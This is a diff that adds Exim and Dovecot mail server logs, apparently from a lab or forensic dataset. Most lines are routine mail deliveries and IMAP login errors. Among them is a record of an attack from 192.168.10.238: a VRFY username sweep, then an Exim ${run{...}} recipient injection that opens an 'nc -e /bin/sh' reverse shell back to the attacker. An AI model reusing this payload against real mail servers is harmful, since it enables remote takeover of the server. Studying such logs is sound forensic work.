@@ -1,0 +1,60 @@
+2020-02-29 00:03:40 1j7pbY-0008Ht-Oi <= kelsey@mail.cup.com U=www-data P=local S=2324 id=20200229000340.Horde.GZ48cGJO82V79Bod2zWze3R@mail.cup.com
+2020-02-29 00:03:40 1j7pbY-0008Ht-Oi => latrice <latrice@mail.cup.com> R=local_user T=mail_spool
+2020-02-29 00:03:40 1j7pbY-0008Ht-Oi => maile <maile@mail.cup.com> R=local_user T=mail_spool
+2020-02-29 00:03:40 1j7pbY-0008Ht-Oi Completed
+2020-02-29 00:04:23 1j7pcF-0008Ic-AW <= karri@mail.cup.com U=www-data P=local S=1370 id=20200229000423.Horde.zTR6H5WsDEhVuP5_htB0eUC@mail.cup.com
+2020-02-29 00:04:23 1j7pcF-0008Ic-AW => georgie <georgie@mail.cup.com> R=local_user T=mail_spool
+2020-02-29 00:04:23 1j7pcF-0008Ic-AW Completed
+2020-02-29 00:04:25 Start queue run: pid=31912
+2020-02-29 00:04:25 End queue run: pid=31912
+2020-02-29 00:05:31 1j7pdL-0008J0-Ph <= karri@mail.cup.com U=www-data P=local S=1098 id=20200229000531.Horde.QgHry8gUHCHu_A6dJkCayVd@mail.cup.com
+2020-02-29 00:05:32 1j7pdL-0008J0-Ph => bertie <bertie@mail.cup.com> R=local_user T=mail_spool
+2020-02-29 00:05:32 1j7pdL-0008J0-Ph => kelsey <kelsey@mail.cup.com> R=local_user T=mail_spool
+2020-02-29 00:05:32 1j7pdL-0008J0-Ph Completed
+2020-02-29 00:05:54 1j7pdi-0008JH-Up <= della@mail.cup.com U=www-data P=local S=1362 id=20200229000554.Horde.aWcJpV6Hqlt-_-PPEEqqf4C@mail.cup.com
+2020-02-29 00:05:55 1j7pdi-0008JH-Up => irwin <irwin@mail.cup.com> R=local_user T=mail_spool
+2020-02-29 00:05:55 1j7pdi-0008JH-Up Completed
+2020-02-29 00:10:01 1j7phh-0008LZ-6q <= della@mail.cup.com U=www-data P=local S=6269 id=20200229001000.Horde.WV1xjZxgAZsuMh8KFDptL2k@mail.cup.com
+2020-02-29 00:10:01 1j7phh-0008LZ-6q Completed
+2020-02-29 00:11:25 1j7pj3-0008MH-Ft <= kelsey@mail.cup.com U=www-data P=local S=1215 id=20200229001125.Horde.M-oOnyrz8bG9M_ff49U_IXl@mail.cup.com
+2020-02-29 00:11:25 1j7pj3-0008MH-Ft Completed
+2020-02-29 00:34:25 Start queue run: pid=32425
+2020-02-29 00:34:25 End queue run: pid=32425
+2020-02-29 01:04:25 Start queue run: pid=32589
+2020-02-29 01:04:25 End queue run: pid=32589
+2020-03-04 19:17:34 no host name found for IP address 192.168.10.238
+2020-03-04 19:21:48 no host name found for IP address 192.168.10.238
+2020-03-04 19:21:48 no host name found for IP address 192.168.10.238
+2020-03-04 19:21:48 no host name found for IP address 192.168.10.238
+2020-03-04 19:21:48 no host name found for IP address 192.168.10.238
+2020-03-04 19:21:48 no host name found for IP address 192.168.10.238
+2020-03-04 19:21:48 VRFY failed for boyce@cup.com H=(x) [192.168.10.238]
+2020-03-04 19:21:48 VRFY failed for terina@cup.com H=(x) [192.168.10.238]
+2020-03-04 19:21:48 VRFY failed for casey@cup.com H=(x) [192.168.10.238]
+2020-03-04 19:21:48 VRFY failed for lida@cup.com H=(x) [192.168.10.238]
+2020-03-04 19:21:48 VRFY failed for nereida@cup.com H=(x) [192.168.10.238]
+2020-03-04 19:21:48 VRFY failed for gabriella@cup.com H=(x) [192.168.10.238]
+2020-03-04 19:36:19 1j9ZoZ-0002Jk-9W ** ${run{\x2fbin\x2fsh\t-c\t\x22nc\t-e\t\x2fbin\x2fsh\t192.168.10.238\t9963\x22}}@localhost: Too many "Received" headers - suspected mail loop
+2020-03-04 19:38:19 1j9ZoZ-0002Jk-9W Frozen (delivery error message)
+2020-03-04 20:04:25 1j9ZoZ-0002Jk-9W Message is frozen
+2020-03-04 20:34:25 1j9ZoZ-0002Jk-9W Message is frozen
+2020-03-04 21:04:25 1j9ZoZ-0002Jk-9W Message is frozen
+2020-03-04 21:34:25 1j9ZoZ-0002Jk-9W Message is frozen
+2020-03-04 22:04:25 1j9ZoZ-0002Jk-9W Message is frozen
+Feb 29 00:00:12 mail-0 dovecot: imap-login: Login: user=<karri>, method=PLAIN, rip=127.0.0.1, lip=127.0.0.1, mpid=31781, secured, session=<tw5fo6ufSoV/AAAB>
+Feb 29 00:00:12 mail-0 dovecot: imap(karri): Logged out in=26 out=471
+Feb 29 00:00:14 mail-0 dovecot: imap-login: Login: user=<karri>, method=PLAIN, rip=127.0.0.1, lip=127.0.0.1, mpid=31784, secured, session=<16xyo6ufTIV/AAAB>
+Feb 29 00:00:14 mail-0 dovecot: imap(karri): Error: file_dotlock_create(/var/mail/karri) failed: Permission denied (euid=1008(karri) egid=1008(karri) missing +w perm: /var/mail, we're not in group 8(mail), dir owned by 0:8 mode=0775) (set mail_privileged_group=mail)
+Feb 29 00:00:14 mail-0 dovecot: imap(karri): Logged out in=177 out=1115
+Feb 29 00:00:23 mail-0 dovecot: imap-login: Login: user=<kelsey>, method=PLAIN, rip=127.0.0.1, lip=127.0.0.1, mpid=31790, secured, session=<E4j9o6ufUIV/AAAB>
+Feb 29 00:00:23 mail-0 dovecot: imap(kelsey): Error: file_dotlock_create(/var/mail/kelsey) failed: Permission denied (euid=1005(kelsey) egid=1005(kelsey) missing +w perm: /var/mail, we're not in group 8(mail), dir owned by 0:8 mode=0775) (set mail_privileged_group=mail)
+Feb 29 00:00:23 mail-0 dovecot: imap(kelsey): Logged out in=79 out=875
+Feb 29 00:00:31 mail-0 dovecot: imap-login: Login: user=<della>, method=PLAIN, rip=127.0.0.1, lip=127.0.0.1, mpid=31792, secured, session=<bbZ3pKufUoV/AAAB>
+Feb 29 00:00:31 mail-0 dovecot: imap(della): Error: file_dotlock_create(/var/mail/della) failed: Permission denied (euid=1013(della) egid=1013(della) missing +w perm: /var/mail, we're not in group 8(mail), dir owned by 0:8 mode=0775) (set mail_privileged_group=mail)
+Feb 29 00:00:31 mail-0 dovecot: imap(della): Logged out in=79 out=873
+Feb 29 00:00:44 mail-0 dovecot: imap(portia): Error: file_dotlock_create(/var/mail/portia) failed: Permission denied (euid=1004(portia) egid=1004(portia) missing +w perm: /var/mail, we're not in group 8(mail), dir owned by 0:8 mode=0775) (set mail_privileged_group=mail)
+Feb 29 07:22:12 mail-0 dovecot: imap-login: Disconnected (auth failed, 2 attempts in 12 secs): user=<sunni>, method=PLAIN, rip=127.0.0.1, lip=127.0.0.1, secured, session=<Vepiz7Gfboh/AAAB>
+Feb 29 08:25:28 mail-0 dovecot: imap-login: Disconnected (auth failed, 2 attempts in 12 secs): user=<maile>, method=PLAIN, rip=127.0.0.1, lip=127.0.0.1, secured, session=<AMClsbKfxox/AAAB>
+Feb 29 15:23:08 mail-0 dovecot: imap-login: Disconnected (auth failed, 2 attempts in 13 secs): user=<danette>, method=PLAIN, rip=127.0.0.1, lip=127.0.0.1, secured, session=<ZWhCh7ifzqh/AAAB>
+Feb 29 15:38:46 mail-0 dovecot: imap-login: Disconnected (auth failed, 2 attempts in 12 secs): user=<daryl>, method=PLAIN, rip=127.0.0.1, lip=127.0.0.1, secured, session=<t+05v7ifYqp/AAAB>
+Mar  4 19:17:33 mail dovecot: imap-login: Disconnected (no auth attempts in 0 secs): user=<>, rip=192.168.10.238, lip=192.168.10.154, session=<B4nCRQygltnAqAru>
